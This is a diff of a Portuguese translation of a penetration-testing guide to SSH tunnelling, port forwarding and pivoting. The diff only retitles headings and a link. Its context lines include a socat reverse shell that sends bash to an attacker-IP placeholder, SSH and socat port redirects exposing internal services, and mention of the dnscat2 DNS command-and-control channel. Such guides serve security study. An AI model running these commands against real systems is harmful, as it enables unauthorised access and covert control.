@@ -43,7 +43,7 @@ Conexão gráfica SSH (X)
 ssh -Y -C <user>@<ip> #-Y is less secure but faster than -X
 ```
 
-### <span class="translation-source-anchor" id="remote-port2port"></span>Porta remota para porta
+### <span class="translation-source-anchor" id="remote-port2port"></span>Porta a porta remota
 
 Abrir uma nova porta no servidor SSH --> Outra porta
 
@@ -57,7 +57,7 @@ ssh -R 0.0.0.0:10521:127.0.0.1:1521 user@10.0.0.1 #Local port 1521 accessible in
 ssh -R 0.0.0.0:10521:10.0.0.1:1521 user@10.0.0.1 #Remote port 1521 accessible in port 10521 from everywhere
 ```
 
-### Porta para porta
+### <span class="translation-source-anchor" id="port2port"></span>Porta a porta
 
 Porta local --> Host comprometido (SSH) --> Third_box:Port
 
@@ -475,7 +475,7 @@ attacker> socat TCP-LISTEN:1337,reuseaddr FILE:`tty`,raw,echo=0
 victim> socat TCP4:<attackers_ip>:1337 EXEC:bash,pty,stderr,setsid,sigint,sane
 ```
 
-### <span class="translation-source-anchor" id="port2port-2"></span>Port2Port
+### <span class="translation-source-anchor" id="port2port-2"></span>Porta a porta
 
 ```bash
 socat TCP4-LISTEN:<lport>,fork TCP4:<redirect_ip>:<rport> &
@@ -672,7 +672,7 @@ ssh <user>@1.1.1.2 -C -c blowfish-cbc,arcfour -o CompressionLevel=9 -D 1080
 
 ### DNSCat2
 
-[**Baixe-o aqui**](https://github.com/iagox86/dnscat2).
+[**Baixe aqui**](https://github.com/iagox86/dnscat2).
 
 O Dnscat2 estabelece um canal criptografado de comando e controle por DNS; os comandos de servidor e cliente abaixo seguem o uso documentado.<sup>[[32]](#references)</sup>
 
